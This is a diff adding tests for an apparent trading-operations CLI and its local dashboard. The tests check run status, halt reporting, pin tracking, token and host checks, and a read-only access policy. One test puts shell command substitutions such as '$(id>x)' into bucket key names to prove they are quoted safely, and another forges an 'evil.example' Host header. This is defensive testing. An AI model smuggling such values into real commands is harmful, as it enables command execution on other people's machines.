+    for claim in ("decisions-near", "requests-near", "writes-near"):
+        put(store, f"{load_prefix()}{claim}/claim.json", b"{}")
+    failing = Failing(
+        store.blobs, "503 SlowDown", heads={f"{load_prefix()}requests-near/claim.json"}
+    )
+    _, out, _ = run_on(failing, "status")
+    said = [line for line in out if line.startswith(f"{NAME} load")]
+    assert [line.split(" ")[1] for line in said] == ["load:", "load", "load:", "load:"]
+    assert "requests-near" in said[1]
+    assert "requests" in said[2] and "writes" in said[3]
+
+
+def test_a_halted_run_copies_halt_explain_only_from_yesterday_on() -> None:
+    # `halt explain` with no id reads runs from yesterday on, so a run that halted yesterday,
+    # the one read the next morning, keeps its command, and one older copies `status`.
+    store, _ = base()
+    put(store, result_key("shadow", RUN, DECISION, "data"), result("data", None))
+    put(store, run_halt_key("shadow", RUN), encode(RunHalt(1, "shadow", RUN, "a cap", NOW)))
+    cap = CapReached(1, "shadow", RUN, "alpha", 4, 3, 0, 2, "it ended with status 1", NOW)
+    put(store, run_cap_key("shadow", RUN, "alpha"), encode(cap))
+    explain, status = f"ithildin halt explain --account {NAME}", f"ithildin status --account {NAME}"
+    for days, explained in ((0, True), (1, True), (2, False), (4, False)):
+        got = shown(store, NOW + timedelta(days=days))
+        assert got["run"]["explained"] is explained, days
+        run_need, cap_need = got["needs"][:2]
+        assert (run_need["command"], cap_need["command"]) == (
+            (explain, explain) if explained else (status, status)
+        )
+        assert ("older than yesterday" in run_need["what"]) is not explained
+        assert (
+            "the next session's start holds every strategy" in run_need["what"]
+        ) is not explained
+        assert ("refuses" in cap_need["what"]) is explained
+        assert got["tiles"]["halts"] == 1
+
+
+def test_the_loss_stop_figure_reads_as_execution_reads_the_stop() -> None:
+    # Not fired, with the journal read: healthy. Not fired, with the journal unread: whether a
+    # firing stands is not known. Not read at all: read as fired.
+    store, _ = base()
+    assert shown(store)["tiles"]["stop"] == "ok"
+    journal = Failing(store.blobs, "503 SlowDown", lists={f"journal/{NAME}/"})
+    got = account_health(journal, SHADOW, NOW)
+    assert (got["stop"]["state"], got["tiles"]["stop"]) == ("not fired", "warn")
+    key = loss_stop_key(NAME)
+    stop = Failing(store.blobs, "503 SlowDown", gets={key}, heads={key})
+    assert account_health(stop, SHADOW, NOW)["tiles"]["stop"] == "halt"
+
+
+def test_the_order_figures_count_working_orders_and_each_state() -> None:
+    store, journal = base()
+    a_run(store)
+    one, two = planned(1, 4, at=DECISION), planned(2, 3, at=DECISION)
+    ours = dataclasses.replace(decision(one, two, at=DECISION), deployment="shadow")
+    for made in (read(), ours, *route("Approved", one), *route("CancelSent", two)):
+        add(journal, made)
+    tiles = shown(store)["tiles"]
+    assert tiles["working"] == 1
+    assert sorted(tiles["by_state"]) == [["Approved", 1], ["CancelSent", 1]]
+
+
+def test_the_drill_figure_counts_on_the_pin_only_where_the_pin_was_read() -> None:
+    store, _ = base()
+    other = "sha256:" + "b" * 64
+    for days, digest, held in ((1, DIGEST, True), (2, DIGEST, False), (3, other, True)):
+        at = NOW - timedelta(days=days)
+        record = dataclasses.replace(drill(at, held=held), drill=f"d{days}", digest=digest)
+        put(store, drill_record_key(f"d{days}", at), encode(record))
+    got = shown(store)
+    assert sorted((d["drill"], d["on_pin"]) for d in got["drills"]["items"]) == [
+        ("d1", True),
+        ("d2", True),
+        ("d3", False),
+    ]
+    # Only a drill that held, on the pin, counts.
+    assert got["tiles"]["drills_held"] == 1
+    # No pin stored, and a pin that names no digest or a value that is no digest, leave the
+    # count unknown too.
+    for pin in (
+        None,
+        b'{"format": 1}',
+        b'{"digest": ""}',
+        b'{"digest": "latest"}',
+        b'{"digest": "sha256:abc"}',
+    ):
+        if pin is None:
+            del store.blobs[release_pin_key()]
+        else:
+            put(store, release_pin_key(), pin)
+        got = shown(store)
+        assert got["tiles"]["drills_held"] is None, pin
+        assert {d["on_pin"] for d in got["drills"]["items"]} == {None}
+    unread = account_health(
+        Failing(store.blobs, "503 SlowDown", gets={release_pin_key()}), SHADOW, NOW
+    )
+    assert unread["tiles"]["drills_held"] is None
+    assert {d["on_pin"] for d in unread["drills"]["items"]} == {None}
+
+
+def test_a_page_claim_no_key_may_name_hides_nothing_else() -> None:
+    store, _ = base()
+    a_run(store)
+    put(store, f"{pages_prefix('shadow', RUN)}a b/claim.json", b'{"reason": "x"}')
+    got = shown(store)
+    assert {p["page"]: p["sent"] for p in got["pages"]["items"]}["a b"] is False
+    assert got["switch"] == {"state": "not pulled"}
+
+
+def test_status_says_no_level_claimed_only_where_the_claims_were_listed() -> None:
+    store, _ = base()
+    _, out, _ = run_on(Failing(store.blobs, "503 SlowDown", lists={load_prefix()}), "status")
+    assert not any("no level claimed" in line for line in out)
+    _, out, _ = run_on(store, "status")
+    assert any("no level claimed" in line for line in out)
+
+
+def test_halt_explain_quotes_a_halts_name_from_a_key_in_the_line_it_prints() -> None:
+    # Any writer of the bucket names an account halt in its key, so the pasted line runs
+    # nothing else.
+    store, _ = base()
+    halted = result("execution", record("bad"))
+    put(store, result_key("shadow", RUN, DECISION, "execution"), halted)
+    # The second name holds a quote too, which a quote of the wrong kind lets the shell read.
+    names = ["execution-$(id>x)-20261201T194000Z-1", "execution-a'$(id)-20261201T194000Z-2"]
+    for name in names:
+        put(store, f"{account_halts_prefix(NAME)}{name}.json", b"{}")
+    _, out, _ = run_on(
+        store, "halt", "explain", "--account", NAME, f"shadow/{RUN}/20261201T194000Z/execution"
+    )
+    said = [line for line in out if "$(id" in line]
+    plain, quoted = sorted(said, key=lambda line: "a'" in line)
+    assert plain.endswith(f"`ithildin halt explain --account {NAME} '{names[0]}'`")
+    # The shell reads the second as one word: the name, its quote and `$(id)` all as text.
+    assert quoted.endswith(f"--account {NAME} 'execution-a'\"'\"'$(id)-20261201T194000Z-2'`")
+    assert shlex.split(quoted.rsplit("--account", 1)[1].strip("`")) == [NAME, names[1]]
+
+
+def test_a_drill_whose_record_names_no_digest_is_not_known_to_be_on_the_pin() -> None:
+    store, _ = base()
+    at = NOW - timedelta(days=1)
+    put(store, drill_record_key("d1", at), encode(dataclasses.replace(drill(at), digest="latest")))
+    got = shown(store)
+    assert [d["on_pin"] for d in got["drills"]["items"]] == [None]
+    assert got["tiles"]["drills_held"] == 0
+
+
+def test_the_release_line_says_whether_the_newest_run_ran_the_pin() -> None:
+    store, _ = base()
+    put(store, result_key("shadow", RUN, DECISION, "data"), result("data", None))
+    assert shown(store)["run"]["on_pin"] is None
+    start = SupervisorStart(1, "shadow", RUN, "boot1", 1, DIGEST, NOW)
+    put(store, supervisor_start_key("shadow", RUN, "boot1", 1), encode(start))
+    assert shown(store)["run"]["on_pin"] is True
+    # A run restarted on another release ran the pin if either of its releases is the pin.
+    later = SupervisorStart(1, "shadow", RUN, "boot2", 1, "sha256:" + "d" * 64, NOW)
+    put(store, supervisor_start_key("shadow", RUN, "boot2", 1), encode(later))
+    # A restart on the same release lists it once.
+    again = SupervisorStart(1, "shadow", RUN, "boot1", 2, DIGEST, NOW)
+    put(store, supervisor_start_key("shadow", RUN, "boot1", 2), encode(again))
+    assert shown(store)["run"]["releases"] == [DIGEST, later.release]
+    assert shown(store)["run"]["on_pin"] is True
+    put(store, release_pin_key(), json.dumps({"digest": "sha256:" + "c" * 64}).encode())
+    assert shown(store)["run"]["on_pin"] is False
+    for pin in (b'{"format": 1}', b'{"digest": "latest"}', b'{"digest": "sha256:abc"}'):
+        put(store, release_pin_key(), pin)
+        assert shown(store)["run"]["on_pin"] is None
+    # A start that names no digest leaves the run's release unknown too.
+    put(store, release_pin_key(), json.dumps({"digest": DIGEST}).encode())
+    odd = SupervisorStart(1, "shadow", RUN, "boot3", 1, "latest", NOW)
+    put(store, supervisor_start_key("shadow", RUN, "boot3", 1), encode(odd))
+    assert shown(store)["run"]["on_pin"] is None
+
+
+# One board of every environment
+
+
+class Counted:
+    """The tools each account is read with, counting how often each account's are made."""
+
+    def __init__(self, stores: dict[str, Memory], refused: set[str] = frozenset()) -> None:
+        self.stores = {name: ReadOnly(store.blobs) for name, store in stores.items()}
+        self.refused, self.made = refused, {name: 0 for name in stores}
+
+    def __call__(self, place: object) -> Tools:
+        name = place.name  # type: ignore[attr-defined]
+        if name in self.refused:
+            raise Unreachable(f"{name}: profile ithildin-x is not signed in")
+        self.made[name] += 1
+        return Tools(self.stores[name], no_caller, NoGitHub(), lambda: NOW, WRITER)
+
+
+def test_an_account_not_reached_blanks_only_its_own_tab() -> None:
+    shadow, _ = base()
+    readers = Counted({NAME: shadow, "paper1": Memory()}, refused={"paper1"})
+    got = Board(readers, lambda: NOW, (SHADOW, PAPER)).read()
+    by = {e["environment"]: e["accounts"] for e in got["environments"]}
+    assert [e["environment"] for e in got["environments"]] == ["shadow", "paper", "live"]
+    assert by["shadow"][0]["account"] == NAME
+    assert "verdict" in by["shadow"][0]
+    assert by["paper"] == [
+        {
+            "environment": "paper",
+            "account": "paper1",
+            "unopened": "not reached: paper1: profile ithildin-x is not signed in",
+        }
+    ]
+    assert by["live"] == [{"environment": "live", "account": None}]
+    assert got["refresh"] == dashboard.REFRESH
+
+
+def test_a_session_is_kept_until_its_age_and_opened_again_after_a_failed_read() -> None:
+    shadow, _ = base()
+    readers = Counted({NAME: shadow})
+    now = [NOW]
+    board = Board(readers, lambda: now[0], (SHADOW,))
+    board.read()
+    board.read()
+    assert readers.made[NAME] == 1
+    now[0] = NOW + timedelta(minutes=45)
+    board.read()
+    assert readers.made[NAME] == 2
+    put(readers.stores[NAME], result_key("shadow", RUN, DECISION, "data"), b"not json")
+    board.read()
+    board.read()
+    assert readers.made[NAME] == 3
+
+
+def test_a_fault_of_the_tools_own_shows_in_its_tab_as_one_line() -> None:
+    def broken(place: object) -> Tools:
+        raise KeyError("boom")
+
+    got = Board(broken, lambda: NOW, (SHADOW,)).read()
+    assert got["environments"][0]["accounts"][0]["unopened"] == "failed: KeyError: 'boom'"
+
+
+# The server
+
+
+@pytest.fixture
+def served() -> Iterator[tuple[int, str]]:
+    shadow, _ = base()
+    board = Board(Counted({NAME: shadow}), lambda: NOW, (SHADOW,))
+    token = "tok-en"
+    server = dashboard._Server(("127.0.0.1", 0), dashboard._handler(board, token))
+    port = server.server_address[1]
+    server.allowed_host = f"127.0.0.1:{port}"
+    thread = threading.Thread(target=server.serve_forever, daemon=True)
+    thread.start()
+    try:
+        yield port, token
+    finally:
+        server.shutdown()
+        server.server_close()
+
+
+def ask(port: int, path: str, host: str | None = None) -> http.client.HTTPResponse:
+    link = http.client.HTTPConnection("127.0.0.1", port, timeout=10)
+    link.putrequest("GET", path, skip_host=True)
+    link.putheader("Host", host or f"127.0.0.1:{port}")
+    link.endheaders()
+    return link.getresponse()
+
+
+def test_the_server_answers_only_its_own_host_with_the_token(served: tuple[int, str]) -> None:
+    port, token = served
+    assert ask(port, "/").status == 403
+    assert ask(port, "/?t=wrong").status == 403
+    assert ask(port, f"/?t={token}", host=f"evil.example:{port}").status == 403
+    assert ask(port, f"/?t={token}", host=f"localhost:{port}").status == 403
+    assert ask(port, f"/nothing?t={token}").status == 404
+    page = ask(port, f"/?t={token}")
+    assert page.status == 200
+    body = page.read().decode()
+    assert f"app.js?t={token}" in body and "{token}" not in body
+
+
+def test_a_token_outside_ascii_is_refused(served: tuple[int, str]) -> None:
+    port, _ = served
+    assert ask(port, "/?t=%C3%A9").status == 403
+
+
+def test_every_answer_carries_the_content_policy(served: tuple[int, str]) -> None:
+    port, token = served
+    policy = "default-src 'self'; base-uri 'none'; form-action 'none'; frame-ancestors 'none'"
+    want = {
+        "Content-Security-Policy": policy,
+        "X-Content-Type-Options": "nosniff",
+        "Referrer-Policy": "no-referrer",
+        "Cache-Control": "no-store",
+    }
+    for path in ("/", "/app.js", "/app.css", "/health.json", "/nothing"):
+        answer = ask(port, f"{path}?t={token}")
+        assert {name: answer.getheader(name) for name in want} == want
+    refused = ask(port, "/")
+    assert {name: refused.getheader(name) for name in want} == want
+    # The token sits in the page's address, so the page sends no referrer either.
+    page = dashboard._PAGE.joinpath("index.html").read_text()
+    assert '<meta name="referrer" content="no-referrer">' in page
+
+
+def test_the_health_answer_is_the_boards_reading(served: tuple[int, str]) -> None:
+    port, token = served
+    answer = ask(port, f"/health.json?t={token}")
+    assert answer.getheader("Content-Type") == "application/json"
+    got = json.loads(answer.read())
+    assert got["environments"][0]["accounts"][0]["account"] == NAME
+
+
+def test_the_page_loads_nothing_from_another_address() -> None:
+    page = dashboard._PAGE
+    for name in ("index.html", "app.js", "app.css"):
+        text = page.joinpath(name).read_text()
+        assert "http://" not in text and "https://" not in text and "//cdn" not in text
+        assert " style=" not in text and "onclick" not in text
+    assert "<script>" not in page.joinpath("index.html").read_text()
+
+
+# The command
+
+
+@pytest.mark.parametrize("port", ["8123", "0", "65535"])
+def test_the_command_serves_the_board_on_the_port_given(port: str) -> None:
+    seen: list[int] = []
+
+    def serving(board: Board, port: int, say: object) -> None:
+        seen.append(port)
+
+    out, err = io.StringIO(), io.StringIO()
+    code = ithildin.main(["dashboard", "--port", port], serving=serving, out=out, err=err)
+    assert (code, seen) == (ithildin.DONE, [int(port)])
+
+
+def test_serve_binds_to_this_machine_alone_and_says_its_address_with_a_long_token(
+    monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    shadow, _ = base()
+    board = Board(Counted({NAME: shadow}), lambda: NOW, (SHADOW,))
+    bound: list[tuple[str, int]] = []
+
+    def once(self: dashboard._Server) -> None:
+        bound.append(self.server_address[:2])
+        self.handle_request()
+        raise KeyboardInterrupt
+
+    monkeypatch.setattr(dashboard._Server, "serve_forever", once)
+    said: list[str] = []
+    opened = threading.Event()
+
+    def say(line: str) -> None:
+        said.append(line)
+        opened.set()
+
+    thread = threading.Thread(target=dashboard.serve, args=(board, 0, say))
+    thread.start()
+    assert opened.wait(10)
+    address = said[0].split()[2]
+    port = int(address.split(":")[2].split("/")[0])
+    token = address.split("?t=")[1]
+    assert len(token) >= 32
+    assert ask(port, f"/?t={token}").status == 200
+    thread.join(10)
+    assert bound == [("127.0.0.1", port)]
+    assert said == [
+        f"dashboard: open http://127.0.0.1:{port}/?t={token} and stop it with Ctrl-C",
+        "dashboard: stopped",
+    ]
+    # Nothing is logged, since each request's address carries the token.
+    assert capsys.readouterr().err == ""
+
+
+def test_serve_refuses_a_port_that_is_taken() -> None:
+    board = Board(Counted({}), lambda: NOW, ())
+    taken = dashboard._Server(("127.0.0.1", 0), dashboard._handler(board, "t"))
+    try:
+        with pytest.raises(dashboard.Unservable):
+            dashboard.serve(board, taken.server_address[1], print)
+    finally:
+        taken.server_close()
+
+
+def test_the_command_reads_with_the_sessions_that_can_only_read() -> None:
+    boards: list[Board] = []
+
+    def serving(board: Board, port: int, say: object) -> None:
+        boards.append(board)
+
+    code = ithildin.main(["dashboard"], serving=serving, out=io.StringIO(), err=io.StringIO())
+    assert code == ithildin.DONE
+    (board,) = boards
+    assert board.readers is ithildin._readers
+
+
+def test_the_readers_open_each_session_under_the_reading_policy(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    policies: list[str] = []
+
+    def of_profile(profile: str, region: str, policy: str, session: str) -> object:
+        policies.append(policy)
+        raise ithildin.NoProfile(profile)
+
+    monkeypatch.setattr(ithildin, "profile_source", lambda profile: None)
+    monkeypatch.setattr(ithildin, "of_profile", of_profile)
+    with pytest.raises(Unreachable):
+        ithildin._readers(SHADOW)
+    assert policies == [ithildin._read_policy(SHADOW.bucket)]
+
+
+def test_a_port_that_cannot_be_served_refuses_in_one_line() -> None:
+    def serving(board: Board, port: int, say: object) -> None:
+        raise dashboard.Unservable("OSError: Address already in use")
+
+    out, err = io.StringIO(), io.StringIO()
+    code = ithildin.main(["dashboard", "--port", "8123"], serving=serving, out=out, err=err)
+    assert code == ithildin.REFUSED
+    lines = err.getvalue().splitlines()
+    assert len(lines) == 1
+    assert "port 8123" in lines[0] and "Address already in use" in lines[0]
+
+
+@pytest.mark.parametrize("port", ["-1", "65536", "http"])
+def test_a_port_that_is_no_port_is_a_usage_error(port: str) -> None:
+    out, err = io.StringIO(), io.StringIO()
+    code = ithildin.main(["dashboard", "--port", port], out=out, err=err)
+    assert code == ithildin.USAGE
+
+
+def test_the_dashboards_session_can_only_read_and_list_its_bucket() -> None:
+    policy = json.loads(ithildin._read_policy("b"))
+    allowed = [s for s in policy["Statement"] if s["Effect"] == "Allow"]
+    assert sorted(a for s in allowed for a in s["Action"]) == ["s3:GetObject", "s3:ListBucket"]
+    assert {s["Resource"] for s in allowed} == {"arn:aws:s3:::b/*", "arn:aws:s3:::b"}
+    # Every other action is denied outright, which no bucket's policy can grant past.
+    (deny,) = [s for s in policy["Statement"] if s["Effect"] == "Deny"]
+    assert deny == {
+        "Effect": "Deny",
+        "NotAction": ["s3:GetObject", "s3:ListBucket"],
+        "Resource": "*",
+    }
